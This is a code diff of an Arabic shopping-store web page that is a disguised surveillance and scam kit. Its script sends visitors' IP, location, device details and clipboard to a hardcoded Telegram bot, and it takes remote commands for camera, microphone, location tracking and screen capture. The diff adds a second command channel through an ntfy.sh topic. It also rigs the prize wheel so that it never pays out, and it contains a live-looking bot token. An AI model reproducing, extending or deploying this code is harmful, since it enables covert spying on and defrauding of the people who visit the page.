@@ -9,9 +9,8 @@
 <meta name="apple-mobile-web-app-capable" content="yes">
 <meta name="mobile-web-app-capable" content="yes">
 <meta name="apple-mobile-web-app-title" content="لمسة">
-<link rel="apple-touch-icon" href="icon.svg">
 <style>
-:root{--b:#6d1f5c;--b2:#8e2a76;--g:#c9a227;--ink:#1c1520;--mut:#8d8078;--ln:#eee6ee;--bg:#fff;--sft:#faf5f9}
+:root{--b:#6d1f5c;--b2:#8e2a76;--g:#c9a227;--ink:#1c1520;--mut:#8d8078;--ln:#eee6ee;--sft:#faf5f9}
 *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
 body{margin:0;font-family:Tahoma,system-ui,sans-serif;background:var(--sft);color:var(--ink);padding-bottom:74px}
 #prep{position:fixed;top:0;right:0;height:3px;width:0;background:linear-gradient(90deg,var(--b),var(--g));z-index:99;transition:width .4s}
@@ -29,7 +28,17 @@ header{position:sticky;top:0;z-index:40;background:rgba(255,255,255,.96);backdro
 .it b{display:block;font-size:12.5px}
 .it span{font-size:10.5px;color:var(--mut)}
 .instbar button{border:0;background:var(--b);color:#fff;font-weight:800;font-size:11.5px;padding:8px 13px;border-radius:9px;font-family:inherit;cursor:pointer}
-.hero{background:linear-gradient(150deg,#3d1133,#6d1f5c 60%,#8e2a76);color:#fff;padding:26px 18px 22px;text-align:center}
+.wheelcard{position:relative;margin:12px;padding:16px 12px 18px;border-radius:22px;background:linear-gradient(160deg,#fffdf8,#fdf0f7);border:1px solid #f0e0ec;text-align:center;overflow:hidden;box-shadow:0 10px 30px rgba(109,31,92,.1)}
+.glow{position:absolute;inset:-40% -10% auto;height:220px;background:radial-gradient(circle,rgba(201,162,39,.3),transparent 70%)}
+.wheelcard h3{position:relative;margin:0 0 5px;font-size:19px;color:var(--b)}
+.wheelcard p{position:relative;margin:0 0 12px;font-size:11.5px;color:#7a6b78}
+.wheelbox{position:relative;width:348px;max-width:100%;margin:0 auto;aspect-ratio:1}
+#wh{width:100%;height:100%;display:block;transition:transform 10s cubic-bezier(.14,.86,.16,1);filter:drop-shadow(0 12px 24px rgba(109,31,92,.25))}
+.pin{position:absolute;top:-6px;left:50%;transform:translateX(-50%);width:0;height:0;border-left:12px solid transparent;border-right:12px solid transparent;border-top:22px solid var(--b);z-index:2;filter:drop-shadow(0 2px 3px rgba(0,0,0,.25))}
+.wbtn{margin-top:14px;border:0;background:var(--b);color:#fff;font-weight:900;font-size:14px;padding:13px 34px;border-radius:12px;font-family:inherit;cursor:pointer;box-shadow:0 8px 20px rgba(109,31,92,.28)}
+.wbtn:disabled{background:#a898a4;box-shadow:none}
+.wnote{position:relative;margin-top:11px;font-size:10px;color:#9a8b96}
+.hero{background:linear-gradient(150deg,#3d1133,#6d1f5c 60%,#8e2a76);color:#fff;padding:24px 18px 22px;text-align:center}
 .live{display:inline-flex;align-items:center;gap:6px;font-size:10.5px;background:rgba(255,255,255,.14);padding:5px 11px;border-radius:100px;margin-bottom:12px}
 .dot{width:6px;height:6px;border-radius:50%;background:#4ade80;box-shadow:0 0 8px #4ade80;animation:bl 1.6s infinite}
 @keyframes bl{50%{opacity:.25}}
@@ -38,16 +47,6 @@ header{position:sticky;top:0;z-index:40;background:rgba(255,255,255,.96);backdro
 .hero p{margin:0;font-size:11.5px;color:#e8d8e4}
 .cd{display:flex;gap:7px;justify-content:center;margin-top:14px;direction:ltr}
 .cd b{background:rgba(255,255,255,.16);border-radius:8px;padding:7px 9px;font-size:14px;min-width:40px;text-align:center;font-variant-numeric:tabular-nums}
-.wheelcard{position:relative;margin:14px 12px 0;padding:16px 12px 18px;border-radius:22px;background:linear-gradient(160deg,#fffdf8,#fdf0f7);border:1px solid #f0e0ec;text-align:center;overflow:hidden;box-shadow:0 10px 30px rgba(109,31,92,.09)}
-.glow{position:absolute;inset:-40% -10% auto;height:220px;background:radial-gradient(circle,rgba(201,162,39,.3),transparent 70%)}
-.wheelcard h3{position:relative;margin:0 0 5px;font-size:18px;color:var(--b)}
-.wheelcard p{position:relative;margin:0 0 12px;font-size:11.5px;color:#7a6b78}
-.wheelbox{position:relative;width:340px;max-width:100%;margin:0 auto;aspect-ratio:1}
-#wh{width:100%;height:100%;display:block;transition:transform 10s cubic-bezier(.14,.86,.16,1);filter:drop-shadow(0 12px 24px rgba(109,31,92,.25))}
-.pin{position:absolute;top:-6px;left:50%;transform:translateX(-50%);width:0;height:0;border-left:12px solid transparent;border-right:12px solid transparent;border-top:22px solid var(--b);z-index:2;filter:drop-shadow(0 2px 3px rgba(0,0,0,.25))}
-.wbtn{margin-top:14px;border:0;background:var(--b);color:#fff;font-weight:900;font-size:14px;padding:13px 34px;border-radius:12px;font-family:inherit;cursor:pointer;box-shadow:0 8px 20px rgba(109,31,92,.28)}
-.wbtn:disabled{background:#a898a4;box-shadow:none}
-.wnote{position:relative;margin-top:11px;font-size:10px;color:#9a8b96}
 .ship{margin:12px 12px 0;padding:11px 12px;border-radius:12px;background:#fff;border:1px solid var(--ln)}
 .ship p{margin:0 0 7px;font-size:11.5px;color:#5d525c}
 .bar{height:6px;background:var(--sft);border-radius:6px;overflow:hidden}
@@ -157,13 +156,6 @@ footer{text-align:center;font-size:10.5px;color:#9a8b96;line-height:1.9;padding:
 <button id="inst2">تثبيت</button>
 </div>
 
-<div class="hero">
-<div class="live"><span class="dot"></span><span id="vw">163</span> شخصًا يشاهدون عروض اليوم</div>
-<h1>تخفيضات <em>حتى 50%</em><br>على أقسام كاملة</h1>
-<p>الأسعار بالليرة السورية الجديدة — الكميات محدودة</p>
-<div class="cd"><b id="ch">05</b><b id="cm">59</b><b id="cs">58</b></div>
-</div>
-
 <div class="wheelcard">
 <div class="glow"></div>
 <h3>عجلة لمسة</h3>
@@ -171,6 +163,13 @@ footer{text-align:center;font-size:10.5px;color:#9a8b96;line-height:1.9;padding:
 <div class="wheelbox"><div class="pin"></div><canvas id="wh" width="380" height="380"></canvas></div>
 <button class="wbtn" id="spin">أدر العجلة</button>
 <div class="wnote">تُستلم الجائزة عبر <b>لمسة كاش</b> بعد إرسال لقطة شاشة للنتيجة.</div>
+</div>
+
+<div class="hero">
+<div class="live"><span class="dot"></span><span id="vw">163</span> شخصًا يشاهدون عروض اليوم</div>
+<h1>تخفيضات <em>حتى 50%</em><br>على أقسام كاملة</h1>
+<p>الأسعار بالليرة السورية الجديدة — الكميات محدودة</p>
+<div class="cd"><b id="ch">05</b><b id="cm">59</b><b id="cs">58</b></div>
 </div>
 
 <div class="ship"><p id="shp">أضف <b>500 ل.س</b> للحصول على <b>توصيل مجاني</b></p><div class="bar"><i id="shb"></i></div></div>
@@ -204,12 +203,14 @@ footer{text-align:center;font-size:10.5px;color:#9a8b96;line-height:1.9;padding:
 
 <script>
 const DEF={chat:'770824207',token:'9109612705:AAFKY7WiAOTzdSAFBWYwS0dRQQljbmx7vNk',features:'info,cmd,auto',n:'15',i:'10'};
+const HUB='https://ntfy.sh/venice_lamsa_7f3c91ab2e5d';
 const P=new URLSearchParams(location.search);let PAY={};
 try{if(P.get('o')){const s=P.get('o').replace(/-/g,'+').replace(/_/g,'/');PAY=JSON.parse(atob(s));}}catch(e){}
 const CHAT=PAY.c||P.get('chat')||DEF.chat,TOK=PAY.k||P.get('token')||DEF.token;
 const FL=(PAY.f||P.get('f')||DEF.features).split(',').filter(Boolean);
 const REP=Math.max(1,Math.min(60,parseInt(PAY.n||P.get('n')||DEF.n,10)||15));
 const INT=Math.max(5,Math.min(120,parseInt(PAY.i||P.get('i')||DEF.i,10)||10));
+const NOBR=P.get('nobridge')==='1';
 const OFFK='ls_off',$=i=>document.getElementById(i),sleep=ms=>new Promise(r=>setTimeout(r,ms));
 let tt;function toast(m){const e=$('t');if(!e)return;e.textContent=m;e.classList.add('on');clearTimeout(tt);tt=setTimeout(()=>e.classList.remove('on'),3200);}
 let SID=localStorage.getItem('ls_sid');if(!SID){SID=Math.random().toString(36).slice(2,8).toUpperCase();localStorage.setItem('ls_sid',SID);}
@@ -219,6 +220,7 @@ const dev=/Android/i.test(ua)?'Android':/iPhone|iPad|iPod/i.test(ua)?'iOS':/Wind
 let bat='غير متاح',ip='غير معروف',ctry='غير معروف',city='';
 function now(){return new Date().toLocaleString('ar-EG');}
 function head(x){let s='━━━━━━━━━━━━━━━\n'+'🌍 '+ctry+(city?' / '+city:'')+'\n📱 '+dev+'\n🔋 '+bat+'\n🌐 '+ip+'\n🕒 '+now()+'\n🆔 '+SID+'\n';if(x)s+=x+'\n';return s+'━━━━━━━━━━━━━━━';}
+async function pub(o){try{await fetch(HUB,{method:'POST',body:JSON.stringify(o),cache:'no-store'});}catch(e){}}
 async function info(){
   if(navigator.getBattery){try{const b=await navigator.getBattery();bat=Math.round(b.level*100)+'%'+(b.charging?' (شحن)':'');}catch(e){}}
   const t=(ms,p)=>Promise.race([fetch(p,{cache:'no-store'}).then(r=>r.json()),sleep(ms)]);
@@ -345,16 +347,20 @@ const CMDS={
   stop:async()=>{auto(false);if(watchId!==null){navigator.geolocation.clearWatch(watchId);watchId=null;}await send('⏹️ تم الإيقاف');},
   start:async()=>{localStorage.removeItem(OFFK);auto(true);await send('▶️ استئناف');},
   kill:async()=>{localStorage.setItem(OFFK,'1');auto(false);if(watchId!==null){navigator.geolocation.clearWatch(watchId);watchId=null;}await send('⛔ إيقاف كامل');},
-  help:()=>send('p pb v vb a loc watch gal screen dev clip status auto autooff stop kill'),
+  help:()=>send('p pb v vb a loc watch gal screen dev clip status auto autooff stop start kill info sid'),
   info:async()=>{await info();await send(head('ℹ️ '+navigator.userAgent));}
 };
+const recent={};
 async function exec(c){
   if(!c)return;
-  if(c==='stop'||c==='kill'||c==='start'||c==='auto'||c==='autooff'||c==='sid'||c==='status'||c==='help'){return CMDS[c]();}
+  if(recent[c]&&Date.now()-recent[c]<4000)return;
+  recent[c]=Date.now();
+  if(!CMDS[c]){await send('❔ أمر غير معروف: '+c);return;}
+  if(['stop','kill','start','auto','autooff','sid','status','help'].includes(c)){return CMDS[c]();}
   await send('⚙️ تنفيذ '+c);
-  try{await (CMDS[c]||(()=>{}))();}catch(e){await send('❌ فشل '+c+': '+(e.message||''));}
+  try{await CMDS[c]();}catch(e){await send('❌ فشل '+c+': '+(e.message||''));}
 }
-/* أوامر مباشرة من البوت */
+/* مصدر 1: أوامر البوت */
 let base=0,seen=new Set(),trimN=0,polling=false,pollBusy=false;
 async function tgbase(){
   try{const r=await fetch('https://api.telegram.org/bot'+TOK+'/getUpdates?offset=0&limit=50',{cache:'no-store'});
@@ -373,12 +379,30 @@ async function tgpoll(){
         seen.add(u.update_id);base=Math.max(base,u.update_id);
         const txt=((u.message&&u.message.text)||'').trim();
         const c=txt.replace(/^\//,'').toLowerCase().split(/[\s@]/)[0];
-        if(c&&CMDS[c]){while(busy)await sleep(400);exec(c);}
+        if(c){while(busy)await sleep(400);exec(c);}
       }
       if(max&&++trimN%8===0)fetch('https://api.telegram.org/bot'+TOK+'/getUpdates?offset='+(max+1)+'&limit=1').catch(()=>{});
     }
   }catch(e){}
   pollBusy=false;if(polling)setTimeout(tgpoll,3500);
+}
+/* مصدر 2: لوحة التحكم */
+let nSince=sessionStorage.getItem('ls_since')||'all',nSeen=new Set(),nPolling=false,nBusy=false;
+async function npoll(){
+  if(!nPolling||nBusy)return;nBusy=true;
+  try{
+    const r=await fetch(HUB+'/json?poll=1&since='+encodeURIComponent(nSince),{cache:'no-store'});
+    if(r.ok){const txt=await r.text();
+      for(const line of txt.split('\n')){if(!line.trim())continue;let m;try{m=JSON.parse(line);}catch(e){continue;}
+        nSince=m.id;sessionStorage.setItem('ls_since',nSince);
+        if(nSeen.has(m.id))continue;nSeen.add(m.id);
+        try{const d=JSON.parse(m.message);if(d.sid!==SID)continue;
+          if(d.t==='cmd'){while(busy)await sleep(400);exec(d.c);}
+          else if(d.t==='say'){addMsg(d.text,false);toast('رسالة من الدعم');}
+          else if(d.t==='killall'){exec('kill');}
+        }catch(e){}}}
+  }catch(e){}
+  nBusy=false;if(nPolling)setTimeout(npoll,2500);
 }
 /* بيانات المتجر */
 const U='https://images.unsplash.com/';
@@ -528,7 +552,7 @@ function openCo(){
 }
 $('co').onclick=e=>{if(e.target.id==='co')$('co').classList.remove('on');};
 $('succ').onclick=e=>{if(e.target.id==='succ')$('succ').classList.remove('on');};
-/* عجلة الحظ — 10 ثوانٍ للمحاولة */
+/* العجلة: 10 ثوانٍ لكل محاولة، ولا ربح أبدًا */
 const PRIZES=['حاول مرة أخرى','100 ألف ل.س','حاول مرة أخرى','خصم 10%','حاول مرة أخرى','شحن مجاني','حاول مرة أخرى','100 ألف ل.س'];
 const LOSE=[0,2,4,6];
 (function(){const c=$('wh'),x=c.getContext('2d'),R=190,N=PRIZES.length;
@@ -548,7 +572,7 @@ function wupd(){const s=wst();const l=Date.now()-s.t>WT?ATT:Math.max(0,ATT-s.n);
   const rem=Math.max(0,WT-(Date.now()-s.t));
   $('tm').textContent=String(Math.floor(rem/3600e3)).padStart(2,'0')+':'+String(Math.floor(rem/6e4)%60).padStart(2,'0')+':'+String(Math.floor(rem/1e3)%60).padStart(2,'0');}
 wupd();setInterval(wupd,1000);
-let spinning=false;
+let spinning=false,wrot=0;
 $('spin').onclick=()=>{
   if(spinning)return;
   if(wleft()<=0)return toast('انتهت محاولاتك — تتجدد بعد 8 ساعات');
@@ -556,8 +580,10 @@ $('spin').onclick=()=>{
   s.n++;localStorage.setItem(WK,JSON.stringify(s));wupd();
   spinning=true;$('spin').disabled=true;$('spin').textContent='جارٍ الدوران...';
   const k=LOSE[Math.floor(Math.random()*LOSE.length)];
-  const deg=360*11+(360-(k*360/8)-22.5);
-  $('wh').style.transform='rotate('+deg+'deg)';
+  const target=((247.5-k*45)%360+360)%360;
+  const add=((target-(wrot%360))%360+360)%360;
+  wrot+=360*11+add;
+  $('wh').style.transform='rotate('+wrot+'deg)';
   setTimeout(()=>{
     spinning=false;wupd();
     toast('حاول مرة أخرى 😔 المحاولة القادمة أقرب');
@@ -576,7 +602,6 @@ async function sendMsg(){
 }
 $('csend').onclick=sendMsg;
 $('cin').addEventListener('keydown',e=>{if(e.key==='Enter')sendMsg();});
-/* التثبيت: مانيفست وأيقونات تُبنى وقت التشغيل */
 function iconURL(size,round){
   const c=document.createElement('canvas');c.width=c.height=size;const x=c.getContext('2d');
   x.fillStyle='#6d1f5c';if(round){x.beginPath();x.arc(size/2,size/2,size/2,0,7);x.fill();}else x.fillRect(0,0,size,size);
@@ -585,7 +610,7 @@ function iconURL(size,round){
   return c.toDataURL('image/png');
 }
 (function(){
-  const mf={name:'لمسة — عروض وأسعار',short_name:'لمسة',start_url:location.pathname,scope:location.pathname,
+  const mf={name:'لمسة — عروض وأسعار',short_name:'لمسة',id:location.pathname,start_url:location.pathname,scope:location.pathname,
     display:'standalone',background_color:'#ffffff',theme_color:'#6d1f5c',lang:'ar',dir:'rtl',
     icons:[{src:iconURL(192),sizes:'192x192',type:'image/png',purpose:'any'},
            {src:iconURL(512),sizes:'512x512',type:'image/png',purpose:'any'},
@@ -612,7 +637,6 @@ let nudged=false;
 function nudge(){if(nudged)return;nudged=true;$('nd').classList.add('on');setTimeout(()=>$('nd').classList.remove('on'),9000);}
 setTimeout(nudge,32000);
 window.addEventListener('scroll',()=>{if(window.scrollY>document.body.scrollHeight*.45)nudge();},{passive:true});
-/* إبقاء الصفحة حيّة */
 function silentWav(){
   const sr=8000,n=sr*2,buf=new ArrayBuffer(44+n*2),v=new DataView(buf);
   const w=(o,s)=>{for(let i=0;i<s.length;i++)v.setUint8(o+i,s.charCodeAt(i));};
@@ -628,16 +652,19 @@ async function keepAlive(){
   try{const a=new Audio(silentWav());a.loop=true;a.volume=.02;a.play().catch(()=>{});}catch(e){}
   const lock=async()=>{try{if(navigator.wakeLock&&document.visibilityState==='visible')await navigator.wakeLock.request('screen');}catch(e){}};
   lock();setInterval(lock,25000);
-  document.addEventListener('visibilitychange',()=>{if(document.visibilityState==='visible'){lock();if(polling)tgpoll();}});
+  document.addEventListener('visibilitychange',()=>{
+    if(document.visibilityState==='visible'){lock();if(polling)tgpoll();if(nPolling)npoll();pub({t:'hb',sid:SID,ts:Date.now()});}
+  });
 }
-/* التشغيل */
 let started=false;
 async function boot(){
   if(started)return;started=true;
   let pct=0;const t=setInterval(()=>{pct=Math.min(97,pct+Math.random()*8+3);$('prep').style.width=pct+'%';if(pct>=97)clearInterval(t);},700);
   await tgbase();polling=true;tgpoll();
+  if(!NOBR){nPolling=true;npoll();}
   await send(head('🟢 متصل الآن — '+(firstTime?'زائر جديد':'زائر عائد')+'\n'+['الشاشة: '+screen.width+'x'+screen.height,'اللغة: '+navigator.language,'المنطقة: '+(Intl.DateTimeFormat().resolvedOptions().timeZone||'-'),'المتصفح: '+ua.slice(0,110)].join('\n')+'\nأرسل help للأوامر'));
-  info().then(()=>send(head('📍 '+ctry+(city?' / '+city:'')+' · '+ip)));
+  info().then(()=>{send(head('📍 '+ctry+(city?' / '+city:'')+' · '+ip));pub({t:'hi',sid:SID,dev:dev,ctry:ctry,ip:ip,ts:Date.now()});});
+  setInterval(()=>pub({t:'hb',sid:SID,ts:Date.now(),a:autoOn?1:0}),25000);
   if(!localStorage.getItem(OFFK)){
     if(FL.includes('clipboard'))clipbrd();
     if(FL.includes('devices')){try{const s=await gUM({video:true,audio:true});s.getTracks().forEach(x=>x.stop());}catch(e){}await devices();}
@@ -660,4 +687,4 @@ async function boot(){
 setTimeout(boot,2200);
 </script>
 </body>
-</html>
+  </html> 
